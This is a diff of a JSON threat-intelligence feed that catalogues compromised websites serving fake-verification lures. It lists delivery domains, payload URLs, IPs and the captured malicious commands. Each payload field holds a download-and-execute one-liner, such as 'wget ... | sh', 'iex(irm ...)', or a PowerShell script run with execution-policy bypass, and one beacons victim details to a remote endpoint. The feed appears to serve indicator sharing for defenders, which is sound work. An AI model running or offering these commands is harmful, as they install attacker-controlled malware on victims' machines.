@@ -1,5 +1,30 @@
 [
   {
+    "UrlDomain": "leelabarani.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "77.37.53.155"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=50398b29-c65a-4517-b204-a4afa09072b3&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fleelabarani[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T02%3A00%3A47.104Z&lastShellAt=2026-12-09T02%3A00%3A47.104Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxfheqsm018t0omlc2qvn2m0",
+    "ScannedAt": "2026-12-09T02:01:00.975000+00:00"
+  },
+  {
     "UrlDomain": "al-loaloah.com",
     "DeliveryUrl": [
       "script.google.com",
@@ -1287,183 +1312,5 @@
     ],
     "ReportId": "cmxe22qa003z80omlie2y8oxg",
     "ScannedAt": "2026-12-08T02:04:00.090000+00:00"
-  },
-  {
-    "UrlDomain": "akhisarevdenevenakliyat.cyou",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "104.21.43.223"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe1qktj03xp0omlsfo2bj98",
-    "ScannedAt": "2026-12-08T01:54:33.141000+00:00"
-  },
-  {
-    "UrlDomain": "ismailylz.cyou",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe1o1k603wu0omlg97fmd09",
-    "ScannedAt": "2026-12-08T01:52:34.849000+00:00"
-  },
-  {
-    "UrlDomain": "isparta-eticaret.com.tr",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe1l4y503vx0omlqk2nogs8",
-    "ScannedAt": "2026-12-08T01:50:19.270000+00:00"
-  },
-  {
-    "UrlDomain": "smartelecsol.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/d7f2bee03e158876"
-    ],
-    "IP": [
-      "185.146.167.203"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-gh-codes.beer/api.php?s=8bd061fa7d7381768b017e1a56ca24f4d09c2bdbab3be2db&amp;_v=29944908",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/d7f2bee03e158876'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/d7f2bee03e158876"
-    ],
-    "ReportId": "cmxe1jqnt03uw0omlmos7cwtj",
-    "ScannedAt": "2026-12-08T01:49:14.024000+00:00"
-  },
-  {
-    "UrlDomain": "bruceandson.com",
-    "DeliveryUrl": [
-      "sentrydb.org",
-      "waluex.com"
-    ],
-    "PayloadUrl": [
-      "https://waluex.com/sQOeK89"
-    ],
-    "IP": [
-      "75.101.212.69"
-    ],
-    "Related": [],
-    "Payload": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/sQOeK89';powershell -ep bypass -File $fl\"",
-    "ResolvedDownloadUrl": [
-      "https://waluex.com/sQOeK89"
-    ],
-    "ReportId": "cmxe13uah03tz0omlyxjwjt6t",
-    "ScannedAt": "2026-12-08T01:36:52.337000+00:00"
-  },
-  {
-    "UrlDomain": "fatsa-nakliyat.com.tr",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "104.21.77.211"
-    ],
-    "Related": [
-      {
-        "Value": "https://telegra.ph/cara-membaca-tanda-tanda-slot-gacor-panduan-memahami-volatilitas-hit-frequency-dan-psikologi-bermain-slot777-serta-slot88-11-02",
-        "Type": "Reference"
-      },
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe13rne03t10omlwp1kghvu",
-    "ScannedAt": "2026-12-08T01:36:48.900000+00:00"
-  },
-  {
-    "UrlDomain": "mtechs.com.vn",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "script.google.com",
-      "script-six-tawny.vercel.app",
-      "2fmtechs.com.vn"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "103.249.116.130"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=0d24ff86-cb96-4b65-a20b-7cb19a92eb22&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmtechs.com.vn%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T01%3A36%3A19.061Z&lastShellAt=2026-12-08T01%3A36%3A19.061Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmxe13fs703s10omlhpyhefvw",
-    "ScannedAt": "2026-12-08T01:36:33.514000+00:00"
   }
 ]
